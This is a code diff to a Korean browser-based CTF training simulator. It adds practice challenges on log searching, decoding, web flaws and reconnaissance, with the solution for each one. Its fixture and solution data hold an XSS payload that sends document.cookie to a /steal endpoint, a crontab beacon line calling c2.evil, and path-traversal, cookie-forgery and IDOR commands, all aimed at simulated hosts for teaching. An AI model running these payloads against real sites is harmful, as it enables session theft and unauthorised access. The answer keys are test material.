@@ -500,7 +500,7 @@ function writeToFile(p,data,append,euid){const parts=resolvePath(p),par=parentOf
 /* ============================================================
    CTF 커리큘럼
    ============================================================ */
-const CH={1:'기초 · 1. 리눅스 기초',2:'기초 · 2. 파일과 권한',3:'기초 · 3. 인코딩·암호',4:'기초 · 4. 셸·파이프라인',5:'침투 · 5. 권한 상승',6:'분석 · 6. 네트워크',7:'침투 · 7. 웹 보안',8:'분석 · 8. 포너블·포렌식 입문',9:'침투 · 9. 실전 네트워크(도구)',10:'침투 · 10. 실전 웹(도구)',11:'침투 · 11. 실전 Pwn(도구)',12:'분석 · 12. 로그 분석',13:'분석 · 13. 데이터·포렌식',14:'침투 · 14. 웹 침투 심화',15:'침투 · 15. 정찰·열거',16:'침투 · 16. 권한 상승 심화'};
+const CH={1:'기초 · 1. 리눅스 기초',2:'기초 · 2. 파일과 권한',3:'기초 · 3. 인코딩·암호',4:'기초 · 4. 셸·파이프라인',5:'침투 · 5. 권한 상승',6:'분석 · 6. 네트워크',7:'침투 · 7. 웹 보안',8:'분석 · 8. 포너블·포렌식 입문',9:'침투 · 9. 실전 네트워크(도구)',10:'침투 · 10. 실전 웹(도구)',11:'침투 · 11. 실전 Pwn(도구)',12:'분석 · 12. 로그 분석',13:'분석 · 13. 데이터·포렌식',14:'침투 · 14. 웹 침투 심화',15:'침투 · 15. 정찰·열거',16:'침투 · 16. 권한 상승 심화',20:'기초 · 20. 파일·검색 연습',21:'기초 · 21. 디코딩 연습',22:'분석 · 22. 로그·포렌식 연습',23:'침투 · 23. 웹 연습',24:'침투 · 24. 정찰·권한 연습'};
 function suidReader(path,flag){return prog((args,ctx)=>{const n=getByPath(path);if(n&&canRead(n,ctx.euid))return{out:'[권한 상승 성공]\n'+n.data.trim(),code:0,cls:'flag'};return{out:'권한이 부족합니다.',code:1,cls:'err'};},'root','4755');}
 
 const CHALLENGES=[
@@ -900,6 +900,141 @@ const CHALLENGES=[
 ];
 
 /* ============================================================
+   연습 문제 대량 생성 — 각 문제는 solve(정확한 해답)로 자동검증 가능.
+   힌트(hint)는 아래 makeNudge 로 "넛지"로 변환되어 정답을 직접 주지 않는다.
+   ============================================================ */
+(function generatePractice(){
+  const add=o=>CHALLENGES.push(o);
+  const fid=ref=>H('p_'+ref.replace(/-/g,'_'));
+  const b64=t=>btoa(unescape(encodeURIComponent(t)));
+  const rot=t=>t.replace(/[A-Za-z]/g,c=>{const b=c<='Z'?65:97;return String.fromCharCode((c.charCodeAt(0)-b+13)%26+b);});
+  function bigLog(tag,flag,pos,word){let L=[];for(let k=0;k<2500;k++)L.push(tag+' entry '+k+' '+(word||'status=ok'));L.splice(pos||1183,0,tag+' '+flag);return L.join('\n')+'\n';}
+  function ensureDir(name){if(!FS.c[name])FS.c[name]=dir({},'root');return FS.c[name];}
+
+  /* ---- CH20 파일·검색 연습 ---- */
+  [['웹 접근','access'],['방화벽','fw'],['인증','authx'],['프록시','proxy'],['메일','mail'],['DNS','dnslog'],['VPN','vpn'],['IDS','ids'],['API 게이트웨이','api'],['캐시','cache']].forEach((s,i)=>{
+    const ref='20-'+(i+1),fn=s[1]+'.log',fl=fid(ref);
+    add({ch:20,ref,title:s[0]+' 로그 뒤지기',desc:'수천 줄의 '+s[0]+' 로그('+fn+')에 플래그 한 줄이 숨어 있습니다. 패턴 검색으로 찾아내세요.',stages:['로그에서 플래그 패턴이 든 줄을 검색한다'],flag:fl,solve:'grep HACK '+fn,explain:'grep 은 파일에서 특정 패턴이 든 줄만 추출합니다. 방대한 로그 분석의 기본입니다.',setup(){home().c[fn]=file(bigLog(s[1],fl),'tester');}});
+  });
+  ['opt','var','srv'].forEach((d,i)=>{
+    const ref='20-'+(11+i),fl=fid(ref),root='/'+d;
+    add({ch:20,ref,title:root+' 재귀 검색',desc:root+' 아래 여러 폴더 중 한 파일에 플래그가 있습니다. 디렉터리 전체를 재귀적으로 검색하세요.',stages:[root+' 아래를 재귀 검색한다'],flag:fl,solve:'grep -r HACK '+root+' 2>/dev/null',explain:'grep -r 은 하위 디렉터리까지 재귀적으로 훑습니다. 파일 위치를 모를 때 유용합니다.',setup(){ensureDir(d).c['proj'+i]=dir({sub:dir({'notes.txt':file('log data\n'+fl+'\n','tester')},'tester')},'tester');}});
+  });
+  ['secret','vault','backup','cred'].forEach((nm,i)=>{
+    const ref='20-'+(14+i),fl=fid(ref),fn='.'+nm;
+    add({ch:20,ref,title:'숨김 파일 ('+nm+')',desc:'홈 디렉터리에 숨김 파일이 있습니다. 모든 파일을 드러내 읽으세요.',stages:['숨김 파일까지 모두 나열','그 파일을 읽기'],flag:fl,nudge:'점(.)으로 시작하는 숨김 파일까지 보이게 하는 옵션이 있습니다 (ls -a). 그다음 그 파일을 읽으세요.',solve:'cat '+fn,explain:'ls -a 는 숨김 파일을 포함해 보여 줍니다. 설정·비밀은 흔히 숨김 파일에 있습니다.',setup(){home().c[fn]=file(fl+'\n','tester');home().c['readme.txt']=file('평범한 파일\n','tester');}});
+  });
+  ['core','cache','driver','daemon'].forEach((nm,i)=>{
+    const ref='20-'+(18+i),fl=fid(ref),fn=nm+'.bin';
+    add({ch:20,ref,title:'바이너리 문자열 ('+nm+')',desc:fn+' 은 실행 파일이라 그냥 열면 깨져 보입니다. 읽을 수 있는 문자열만 뽑아 플래그를 찾으세요.',stages:['바이너리에서 문자열 추출','패턴으로 거르기'],flag:fl,solve:'strings '+fn+' | grep HACK',explain:'strings 는 바이너리 속 출력 가능한 문자열만 뽑습니다. 하드코딩된 비밀을 찾는 기본기입니다.',setup(){let j='';for(let k=0;k<600;k++)j+=String.fromCharCode(1+(k*7)%27);home().c[fn]=file(j+'\x00'+fl+'\x00'+j,'tester');}});
+  });
+
+  /* ---- CH21 디코딩 연습 ---- */
+  for(let i=1;i<=8;i++){const ref='21-'+i,fl=fid(ref),fn='msg'+i+'.b64';
+    add({ch:21,ref,title:'Base64 디코드 #'+i,desc:fn+' 의 내용이 base64 로 인코딩돼 있습니다. 되돌리세요.',stages:['base64 디코드'],flag:fl,solve:'base64 -d '+fn,explain:'Base64 는 암호가 아니라 인코딩입니다. base64 -d 로 원문을 그대로 복원합니다.',setup(){home().c[fn]=file(b64('data='+fl+'\n')+'\n','tester');}});}
+  for(let i=1;i<=5;i++){const ref='21-'+(8+i),fl=fid(ref),fn='rot'+i+'.txt';
+    add({ch:21,ref,title:'ROT13 복호 #'+i,desc:fn+' 는 알파벳을 13칸 민 ROT13 입니다. tr 로 되돌리세요.',stages:['tr 로 ROT13 복원'],flag:fl,solve:"cat "+fn+" | tr 'A-Za-z' 'N-ZA-Mn-za-m'",explain:'ROT13 은 알파벳을 13칸 미는 치환 암호입니다. tr 로 다시 13칸 밀면 복원됩니다.',setup(){home().c[fn]=file(rot(fl)+'\n','tester');}});}
+  for(let i=1;i<=5;i++){const ref='21-'+(13+i),fl=fid(ref),fn='back'+i+'.txt';
+    add({ch:21,ref,title:'역순 문자열 #'+i,desc:fn+' 의 문자열이 거꾸로 적혀 있습니다. 되돌리세요.',stages:['rev 로 뒤집기'],flag:fl,solve:'rev '+fn,explain:'rev 는 각 줄의 문자 순서를 뒤집습니다. 거꾸로 저장된 문자열을 원래대로 돌립니다.',setup(){home().c[fn]=file([...fl].reverse().join('')+'\n','tester');}});}
+  for(let i=1;i<=5;i++){const ref='21-'+(18+i),fl=fid(ref),fn='enc'+i+'.txt';
+    add({ch:21,ref,title:'이중 인코딩 #'+i,desc:fn+' 은 "뒤집은 뒤 base64" 로 이중 인코딩돼 있습니다. 파이프로 연쇄 해독하세요.',stages:['base64 디코드 → rev'],flag:fl,solve:'cat '+fn+' | base64 -d | rev',explain:'여러 겹이면 바깥부터 벗깁니다. base64 로 디코드한 뒤 rev 로 뒤집으면 원문이 나옵니다.',setup(){home().c[fn]=file(b64([...fl].reverse().join(''))+'\n','tester');}});}
+
+  /* ---- CH22 로그·분석 연습 ---- */
+  for(let i=1;i<=5;i++){const ref='22-'+i,fl=fid(ref),fn='svc'+i+'.log';
+    add({ch:22,ref,title:'비정상 한 줄 #'+i,desc:fn+' 은 거의 전부 health=OK 입니다. 정상을 걸러내 비정상만 남기세요.',stages:['정상(OK) 제외'],flag:fl,solve:'grep -v OK '+fn,explain:'grep -v 는 패턴에 맞지 않는 줄만 남깁니다. 정상을 제거하면 이상 징후가 드러납니다.',setup(){let L=[];for(let k=0;k<200;k++)L.push('['+k+'] health=OK');L.splice(97,0,'[97] health=CRITICAL '+fl);home().c[fn]=file(L.join('\n')+'\n','tester');}});}
+  for(let i=1;i<=5;i++){const ref='22-'+(5+i),fl=fid(ref),fn='audit'+i+'.log';
+    add({ch:22,ref,title:'최근 경보 #'+i,desc:fn+' 의 마지막 줄이 가장 최근 경보입니다. 파일 끝을 확인하세요.',stages:['파일 끝부분 확인'],flag:fl,solve:'tail '+fn,explain:'tail 은 파일 끝을 봅니다. 사건은 시간순이라 마지막 줄이 결정적일 때가 많습니다.',setup(){let L=[];for(let k=1;k<=400;k++)L.push('['+k+'] ok');L.push('[401] ALERT '+fl);home().c[fn]=file(L.join('\n')+'\n','tester');}});}
+  for(let i=1;i<=5;i++){const ref='22-'+(10+i),fl=fid(ref),fn='hist'+i+'.log';
+    add({ch:22,ref,title:'드문 명령 #'+i,desc:fn+' 에서 딱 한 번만 나온 명령이 공격 흔적입니다. 빈도를 세어 찾으세요.',stages:['정렬 후 빈도 계산'],flag:fl,solve:'sort '+fn+' | uniq -c | sort -n | head',explain:'정상 작업은 반복돼 빈도가 높습니다. 빈도 1 인 줄이 비정상입니다.',setup(){let L=[];const c=['ls','cd /','cat f','ps'];for(let k=0;k<200;k++)L.push(c[k%4]);L.push('curl evil/'+fl);home().c[fn]=file(L.join('\n')+'\n','tester');}});}
+  for(let i=1;i<=5;i++){const ref='22-'+(15+i),fl=fid(ref),fn='users'+i+'.csv';
+    add({ch:22,ref,title:'CSV 분석 #'+i,desc:fn+' 의 admin 행 3번째 열(note)에 비밀이 있습니다. 쉼표 기준으로 열을 잘라내세요.',stages:['3번째 열 추출','거르기'],flag:fl,solve:'cut -d, -f3 '+fn+' | grep HACK',explain:'cut -d, -f3 은 쉼표 기준 3번째 열만 뽑습니다. 구조화 데이터 분석의 기본입니다.',setup(){const L=['user,role,note','alice,user,ok','root,admin,'+fl,'bob,user,ok'];home().c[fn]=file(L.join('\n')+'\n','tester');}});}
+  for(let i=1;i<=4;i++){const ref='22-'+(20+i),fl=fid(ref),fn='ssh'+i+'.log';
+    add({ch:22,ref,title:'로그인 성공 탐지 #'+i,desc:fn+' 에 수많은 로그인 실패 사이 단 한 번의 성공이 있습니다. 성공만 추리세요.',stages:['성공(Accepted) 로그만 추출'],flag:fl,solve:'grep Accepted '+fn,explain:'수백 건의 Failed 사이 Accepted 한 번이 침입입니다.',setup(){let L=[];for(let k=0;k<200;k++)L.push('Failed password for admin from 10.0.0.'+(k%50));L.splice(123,0,'Accepted password for devops token='+fl);home().c[fn]=file(L.join('\n')+'\n','tester');}});}
+
+  /* ---- CH23 웹 연습 ---- */
+  for(let i=1;i<=5;i++){const ref='23-'+i,fl=fid(ref),p='/area'+i+'-9x';
+    add({ch:23,ref,title:'숨은 경로 #'+i,desc:'robots.txt 가 크롤러에게 숨기려는 경로를 알려 줍니다. 그 경로에 접속하세요.',stages:['robots.txt 확인','숨은 경로 접속'],flag:fl,web:true,solve:'curl http://target.hack'+p,nudge:'robots.txt 에 Disallow 로 적힌 경로를 확인하고, 그 경로에 직접 요청해 보세요 (curl).',explain:'robots.txt 는 숨기고 싶은 경로를 역설적으로 알려 줍니다. 정찰의 기본 단서입니다.',setup(){web({handle(req){if(req.path==='/robots.txt')return{status:200,body:'User-agent: *\nDisallow: '+p+'\n'};if(req.path===p)return{status:200,body:'숨은 디렉터리 노출\n'+fl};if(req.path==='/')return{status:200,body:'메인. /robots.txt 참고'};return{status:404,body:'404'};}});}});}
+  for(let i=1;i<=5;i++){const ref='23-'+(5+i),fl=fid(ref),p='/panel'+i;
+    add({ch:23,ref,title:'쿠키 위조 #'+i,desc:p+' 은 role 쿠키로 권한을 판단합니다. 관리자로 위조해 접근하세요.',stages:['role 쿠키를 admin 으로 위조'],flag:fl,web:true,solve:'curl -b role=admin http://target.hack'+p,explain:'쿠키는 클라이언트가 보내는 값이라 신뢰할 수 없습니다. role=admin 으로 위조하면 통과됩니다.',setup(){web({handle(req){if(req.path===p){if((req.cookies.role||'')==='admin')return{status:200,body:'관리자 승인\n'+fl};return{status:403,body:'관리자 전용 (role 쿠키 확인)'};}if(req.path==='/')return{status:200,body:p+' 접근 시도'};return{status:404,body:'404'};}});}});}
+  for(let i=1;i<=5;i++){const ref='23-'+(10+i),fl=fid(ref),p='/doc'+i;
+    add({ch:23,ref,title:'IDOR #'+i,desc:p+'/1 은 내 문서입니다. 번호를 바꿔 남의 문서를 읽으세요.',stages:['내 문서(1) 확인','번호 변경(2)'],flag:fl,web:true,solve:'curl http://target.hack'+p+'/2',explain:'식별자(1→2)만 바꿔 남의 자원에 접근하는 것이 IDOR 입니다. 서버가 소유권 검증을 안 할 때 발생합니다.',setup(){web({handle(req){const m=req.path.match(new RegExp('^'+p+'/(\\d+)'));if(m){if(m[1]==='1')return{status:200,body:'내 문서 #1'};if(m[1]==='2')return{status:200,body:'다른 사용자 문서 #2: '+fl};return{status:404,body:'없음'};}if(req.path==='/')return{status:200,body:p+'/<번호> (내 번호 1)'};return{status:404,body:'404'};}});}});}
+  for(let i=1;i<=5;i++){const ref='23-'+(15+i),fl=fid(ref),p='/dl'+i;
+    add({ch:23,ref,title:'경로 탐색 LFI #'+i,desc:p+' 다운로드가 경로를 거르지 않습니다. ../ 로 /etc/passwd 를 읽으세요.',stages:['../ 로 상위 이동','/etc/passwd 읽기'],flag:fl,web:true,solve:'curl http://target.hack'+p+'/../../etc/passwd',explain:'../ 로 웹 루트 밖 파일을 읽는 것이 LFI(경로 탐색)입니다. 입력 정규화가 없으면 뚫립니다.',setup(){web({handle(req){if(req.path.indexOf(p)===0&&/\.\./.test(req.path)&&/passwd/.test(req.path))return{status:200,body:'root:x:0:0::/root:/bin/bash\nflag:x:1000:1000:'+fl+':/home/flag:/bin/sh\n'};if(req.path===p)return{status:200,body:'사용법: '+p+'/<파일>'};if(req.path==='/')return{status:200,body:'다운로드 서비스 '+p};return{status:404,body:'404'};}});}});}
+
+  /* ---- CH24 정찰·권한 연습 ---- */
+  [4444,1337,8081,9001,31337,5555].forEach((port,i)=>{const ref='24-'+(i+1),fl=fid(ref);
+    add({ch:24,ref,title:'숨은 서비스 ('+port+')',desc:'대상에 비표준 포트의 서비스가 떠 있습니다. 포트를 스캔해 찾고 nc 로 배너를 확인하세요.',stages:['포트 스캔','nc 로 접속'],flag:fl,solve:'nc target.hack '+port,explain:'정찰은 열린 포트를 찾고(nmap) 각 포트에 직접 접속해(nc) 배너를 읽는 것에서 시작합니다.',setup(){net({ports:{'target.hack':[{port:22,svc:'ssh'},{port:80,svc:'http'},{port:port,svc:'unknown',banner:'[svc] '+fl}]}});}});});
+  for(let i=1;i<=4;i++){const ref='24-'+(6+i),fl=fid(ref);
+    add({ch:24,ref,title:'환경변수 비밀 #'+i,desc:'배포 과정에서 API 키가 환경변수에 남았습니다. 환경변수를 열거해 찾으세요.',stages:['환경변수 전체 확인'],flag:fl,solve:'env',explain:'배포 스크립트·컨테이너는 토큰을 환경변수에 넣곤 합니다. env 로 열거하면 드러납니다.',setup(){ENV['APIKEY'+i]=fl;ENV.DEPLOY='prod';}});}
+  for(let i=1;i<=4;i++){const ref='24-'+(10+i),fl=fid(ref);
+    add({ch:24,ref,title:'백도어 계정 탐지 #'+i,desc:'/etc/passwd 를 분석해 UID 0 인 수상한 계정을 찾으세요. root 외에 UID 0 이 있으면 백도어입니다.',stages:['passwd 확인','UID 0 계정 식별'],flag:fl,solve:'grep 0:0 /etc/passwd',explain:'root(UID 0) 외에 UID 0 계정이 있으면 백도어 관리자입니다. GECOS 필드에 흔적이 있습니다.',setup(){FS.c.etc.c['passwd']=file('root:x:0:0:root:/root:/bin/bash\ntester:x:1000:1000:tester:/home/tester:/bin/bash\nsvc'+i+':x:0:0:'+fl+':/root:/bin/bash\n','root');}});}
+  for(let i=1;i<=3;i++){const ref='24-'+(14+i),fl=fid(ref);
+    add({ch:24,ref,title:'지속성 크론 #'+i,desc:'예약 작업을 확인해 주기적으로 외부에 접속하는 백도어를 찾으세요.',stages:['crontab 확인'],flag:fl,solve:'cat /etc/crontab',explain:'공격자가 심은 주기적 외부 접속(beacon)은 재부팅 후에도 살아남는 지속성 기법입니다.',setup(){FS.c.etc.c['crontab']=file('# m h dom mon dow user command\n0 3 * * * root /opt/backup.sh\n*/5 * * * * root curl http://c2.evil/b?id='+fl+'\n','root');}});}
+  ['logview','auditor','reporter','monitor','collector2'].forEach((nm,i)=>{const ref='24-'+(17+i),fl=fid(ref);
+    add({ch:24,ref,title:'SUID 악용 ('+nm+')',desc:nm+' 은 root 권한으로 파일을 읽어 주는 SUID 프로그램입니다. 악용해 root 전용 비밀을 읽으세요.',stages:['s 비트 확인','프로그램 실행'],flag:fl,nudge:'SUID(s 비트) 프로그램은 소유자(root) 권한으로 실행됩니다. ls -l 로 확인한 뒤 실행하세요.',solve:'./'+nm,explain:'SUID(4755) 프로그램은 소유자 권한으로 돕니다. root 전용 파일을 읽어 주는 SUID 는 권한 상승 통로입니다.',setup(){getByPath('/root').c['s'+i+'.txt']=file(fl+'\n','root','0600');home().c[nm]=suidReader('/root/s'+i+'.txt',fl);}});});
+})();
+
+/* ---- 힌트는 정답을 직접 주지 않는 '넛지'로, 정확한 풀이 명령은 solve 에 보관(해결 후 공개) ---- */
+function makeNudge(ch){
+  if(ch.nudge)return ch.nudge;
+  const s=ch.solve||'';const t=[];
+  if(/grep -v/.test(s))t.push('정상 패턴을 제외하고 남는 줄을 보세요 (grep -v).');
+  else if(/grep -r/.test(s))t.push('디렉터리 전체를 재귀적으로 검색하는 옵션을 쓰세요 (grep -r).');
+  else if(/grep/.test(s))t.push('특정 패턴이 든 줄만 찾는 검색 도구가 있습니다 (grep).');
+  if(/\bfind\b/.test(s))t.push('이름으로 파일을 시스템 전체에서 찾으세요 (find -name).');
+  if(/base64 -d/.test(s))t.push('암호가 아니라 인코딩입니다 — 디코드해 보세요 (base64 -d).');
+  if(/\|\s*rev\b|(^| )rev /.test(s))t.push('문자열이 뒤집혀 있지 않은지 의심하세요 (rev).');
+  if(/tr '/.test(s))t.push('알파벳이 일정 칸 밀려 있을 수 있습니다 (tr 로 치환, ROT13).');
+  if(/\bcut\b/.test(s))t.push('구분자로 특정 열만 잘라내 보세요 (cut -d -f).');
+  if(/uniq/.test(s))t.push('빈도를 세어 유독 드문 값을 찾으세요 (sort | uniq -c | sort -n).');
+  if(/strings/.test(s))t.push('바이너리 속 읽을 수 있는 문자열만 뽑으세요 (strings).');
+  if(/xxd/.test(s))t.push('바이트를 16진수로 덤프해 ASCII 칸을 읽으세요 (xxd).');
+  if(/\bfile\b/.test(s))t.push('확장자 말고 실제 종류를 확인하세요 (file).');
+  if(/ls -a/.test(s))t.push('숨김 파일까지 모두 보세요 (ls -a).');
+  if(/chmod/.test(s))t.push('읽기 권한이 없으면 권한을 바꿔 보세요 (chmod).');
+  if(/\btail\b/.test(s))t.push('파일의 끝부분을 확인하세요 (tail).');
+  if(/\bhead\b/.test(s))t.push('파일의 앞부분을 확인하세요 (head).');
+  if(/nmap|(^| )nc /.test(s))t.push('열린 포트를 스캔하고 그 포트에 직접 접속해 배너를 보세요 (nmap, nc).');
+  if(/curl -b/.test(s))t.push('쿠키 값을 위조해 보내 보세요 (curl -b).');
+  else if(/curl -H/.test(s))t.push('요청 헤더를 조작해 보세요 (curl -H).');
+  else if(/curl/.test(s)&&/\.\./.test(s))t.push('경로에 ../ 를 넣어 상위 디렉터리로 거슬러 올라가 보세요 (LFI).');
+  else if(/curl/.test(s)&&/(invoice|\/doc|\/\d)/.test(s))t.push('식별자(번호)를 바꿔 다른 사용자 자원에 접근해 보세요 (IDOR).');
+  else if(/curl/.test(s))t.push('웹 서버에 직접 요청을 보내고 robots.txt 같은 단서도 확인하세요 (curl).');
+  if(/sudo/.test(s))t.push('비밀번호 없이 root 로 쓸 수 있는 명령을 확인하세요 (sudo -l).');
+  if(/export PATH|writefile[^;]*\/tmp/.test(s))t.push('절대경로 없이 호출되는 명령을 PATH 앞에서 가로채 보세요.');
+  if(/;\s*cat/.test(s))t.push('입력이 셸에 그대로 들어가면 ; 로 명령을 끼워 넣을 수 있습니다.');
+  if(/\benv\b/.test(s))t.push('환경변수 전체를 열거해 비밀이 남았는지 보세요 (env).');
+  if(/passwd/.test(s))t.push('/etc/passwd 에서 UID 0 인 수상한 계정을 찾으세요.');
+  if(/crontab/.test(s))t.push('예약 작업 목록에 수상한 주기 접속이 있는지 보세요 (crontab).');
+  if(/writefile[^;]*app\.conf/.test(s))t.push('SUID 프로그램이 읽는 설정 파일을 당신이 쓸 수 있는지 확인하고 경로를 바꿔 보세요.');
+  if(/\.\/[A-Za-z]/.test(s)&&!t.length)t.push('SUID(s 비트) 프로그램은 소유자 권한으로 실행됩니다 — ls -l 로 확인 후 실행하세요.');
+  if(!t.length)t.push('문제 설명과 진행 단계를 다시 읽고, 어떤 명령이 이 상황에 맞을지 떠올려 보세요.');
+  return t.join(' ');
+}
+/* 원본 문제들의 정확한 풀이 명령(solve) 보정 + 넛지 */
+const SOLVE_FIX={
+ '1-2':{solve:'cat vault/inner/flag.txt'},
+ '1-5':{solve:'cat /opt/app/data/flag',nudge:'이름을 아는 파일을 시스템 전체에서 찾으세요 (find / -name flag 2>/dev/null). 찾은 경로를 cat 하세요.'},
+ '2-1':{solve:'cat .hidden_flag',nudge:'숨김 파일까지 모두 보이게 한 뒤(ls -a) 그 파일을 읽으세요.'},
+ '2-2':{solve:'chmod +r locked.txt; cat locked.txt'},
+ '2-5':{solve:'cat c',nudge:'확장자 없는 파일들의 실제 종류를 확인하고(file) 텍스트인 파일을 읽으세요.'},
+ '3-3':{solve:'strings blob.bin | grep HACK',nudge:'바이트를 16진수로 떠서 오른쪽 ASCII 칸을 읽으세요 (xxd). strings 로도 추출됩니다.'},
+ '5-1':{solve:'./readflag',nudge:'SUID(s 비트) 프로그램은 소유자(root) 권한으로 실행됩니다. ls -l 로 확인 후 실행하세요.'},
+ '5-4':{solve:'./backup',nudge:'비밀번호 없이 root 로 실행 가능한 명령을 확인하고(sudo -l) 그 프로그램을 실행하세요.'},
+ '6-1':{solve:'nc target.hack 1337'},
+ '6-3':{solve:'curl http://internal.hack/'},
+ '7-1':{solve:'curl http://target.hack/admin-backup-9f2',nudge:'robots.txt 의 Disallow 경로를 확인하고 그 경로에 접속하세요.'},
+ '7-7':{solve:`curl -d "comment=<script>new Image().src='/steal?c='+document.cookie<\/script>" http://target.hack/guestbook; curl http://target.hack/steal`,nudge:'방명록에 스크립트가 든 댓글을 저장(POST)하면 관리자 열람 시 쿠키가 /steal 로 전송됩니다. 그 뒤 /steal 을 확인하세요.'},
+ '8-2':{solve:'strings dump.bin | grep HACK',nudge:'바이트를 16진수로 떠서 ASCII 칸을 읽으세요 (xxd). strings 로도 추출됩니다.'},
+ '9-2':{gui:true,solve:'Tool ▸ Hydra 로 대상 SSH에 사전 대입',nudge:'Tool 폴더의 Hydra 로 대상 SSH 서비스에 사용자/비밀번호 목록을 대입하세요.'},
+ '10-1':{gui:true,solve:'Tool ▸ fuzzer 로 숨은 경로 탐색',nudge:'Tool 폴더의 fuzzer 로 단어 목록을 써서 숨은 경로를 찾으세요.'},
+ '10-2':{gui:true,solve:'Tool ▸ SQLscan 으로 DB 덤프',nudge:'Tool 폴더의 SQLscan 으로 주입 가능한 파라미터를 찾아 DB를 덤프하세요.'},
+ '11-1':{gui:true,solve:'Tool ▸ pwns 로 오버플로 익스플로잇',nudge:'Tool 폴더의 pwns 로 보호기법을 분석하고 버퍼를 넘기는 페이로드를 보내세요.'}
+};
+CHALLENGES.forEach(c=>{const f=SOLVE_FIX[c.ref];if(f){if(f.solve)c.solve=f.solve;if(f.nudge)c.nudge=f.nudge;if(f.gui)c.gui=true;}});
+CHALLENGES.forEach(c=>{if(!c.solve)c.solve=c.hint;c.hint=makeNudge(c);});
+
+/* ============================================================
    타겟 레지스트리 — 문제별 가상 타겟(IP/포트/웹/DB/크리덴셜/바이너리/패킷)
    터미널·파이어울프·Tool 6종이 모두 이 데이터를 읽는다.
    ============================================================ */
@@ -1191,7 +1326,7 @@ function renderCTFApp(){if(!ctfApp)return;const side=ctfApp.querySelector('.ctf-
     +(solvedThis
        ? '<div style="background:#101c15;border:1px solid #244a32;border-left:3px solid #5Cff8f;border-radius:2px;padding:12px 14px">'
          +'<div style="margin-bottom:8px"><span style="color:#8a94a3;font-size:12px">플래그</span><br><code style="'+ansCode+'">'+esc(ch.flag)+'</code></div>'
-         +'<div style="margin-bottom:8px"><span style="color:#8a94a3;font-size:12px">풀이 명령</span><br><code style="'+ansCode+'">'+esc(ch.hint)+'</code></div>'
+         +'<div style="margin-bottom:8px"><span style="color:#8a94a3;font-size:12px">풀이 명령</span><br><code style="'+ansCode+'">'+esc(ch.solve||ch.hint)+'</code></div>'
          +'<div><span style="color:#8a94a3;font-size:12px">해설</span><br><span style="color:#cfd3da;font-size:13.5px;line-height:1.65">'+esc(ch.explain||EXPLAIN[ch.ref]||'')+'</span></div>'
          +'</div>'
        : '<div style="color:#9aa0a8;font-size:13px;background:#15171c;border:1px dashed var(--line);border-radius:2px;padding:12px 14px">이 문제를 해결하면 정답과 상세 해설이 공개됩니다. (힌트는 위에서 바로 볼 수 있어요)</div>')
